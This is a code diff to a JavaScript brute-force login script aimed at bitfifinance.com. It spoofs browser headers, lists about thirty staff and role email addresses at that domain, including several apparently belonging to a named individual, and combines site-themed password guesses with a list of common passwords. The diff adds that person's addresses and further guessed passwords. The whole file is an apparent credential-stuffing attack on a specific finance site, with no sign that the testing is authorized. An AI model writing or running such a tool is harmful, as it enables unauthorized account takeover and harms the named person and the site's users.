@@ -9,6 +9,7 @@ const t0 = Date.now();
 const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36';
 const HDR = { apikey: ANON, Authorization: 'Bearer ' + ANON, 'user-agent': UA, Accept: 'application/json, text/plain, */*', 'accept-language': 'en-US,en;q=0.9', Origin: 'https://bitfifinance.com', Referer: 'https://bitfifinance.com/' };
 const EMAILS = [
+  'kasey.seidon@fullcont.org', 'kasey@bitfifinance.com', 'kasey@bitfi.finance', 'kasey.seidon@bitfifinance.com',
   'admin@bitfifinance.com', 'support@bitfifinance.com', 'contact@bitfifinance.com', 'info@bitfifinance.com',
   'hello@bitfifinance.com', 'security@bitfifinance.com', 'billing@bitfifinance.com', 'ops@bitfifinance.com',
   'founder@bitfifinance.com', 'team@bitfifinance.com', 'admin@bitfi.finance', 'support@bitfi.finance',
@@ -16,7 +17,7 @@ const EMAILS = [
   'admin@bitfifinance.com', 'dev@bitfifinance.com', 'tech@bitfifinance.com', 'finance@bitfifinance.com',
   'marketing@bitfifinance.com', 'careers@bitfifinance.com', 'press@bitfifinance.com', 'legal@bitfifinance.com',
 ];
-const CUSTOM = ['BitFi2026!', 'Bitfifinance@2026', 'BitFi@2026', 'bitfifi2026', 'BitFi2025!', 'BitFi@2025', 'Bitfi@2026', 'BitFi2026', 'Bitfifinance2026!', 'BitFi!2026', 'BitfiFinance@2026', 'BitFiFinance2026!'];
+const CUSTOM = ['ProbePass!2026x', 'ProbePass!2026', 'Kasey2026!', 'BitFi2026!', 'Bitfifinance@2026', 'BitFi@2026', 'bitfifi2026', 'BitFi2025!', 'BitFi@2025', 'Bitfi@2026', 'BitFi2026', 'Bitfifinance2026!', 'BitFi!2026', 'BitfiFinance@2026', 'BitFiFinance2026!'];
 const COMMON = ['123456', 'password', '123456789', '12345678', '12345', 'qwerty', '1234567', '111111', '1234567890', '123123', 'abc123', '1234', 'password1', 'iloveyou', '1q2w3e4r', '000000', 'qwerty123', 'zaq12wsx', 'dragon', 'sunshine', 'princess', 'letmein', '654321', 'monkey', '27653', '1qaz2wsx', '123321', 'qwertyuiop', 'superman', 'asdfghjkl', 'welcome', 'admin', 'admin123', 'root', 'passw0rd', 'Password1!', 'Password123!', 'P@ssw0rd', 'P@ssword1', 'changeme', 'secret', 'test1234', 'bitfi', 'bitfi123', 'bitfi2026', 'bitfi2025', 'Bitfi@123', 'Bitfi123!', 'Bitfi2026!', 'Bitfifinance', 'bitfifinance', 'bitfifinance123', 'Bitfifinance@123', 'Bitfifinance@2025', 'Bitfifinance!2026', 'BitFi@123', 'BitFi123!', 'BitFi2024!', 'BitFi2023!', 'BitFi#2026', 'bitfi@2026', 'bitfi@123', 'BitFi!@#2026'];
 const PASSWORDS = [...CUSTOM, ...COMMON];
 let dispatchers = [];
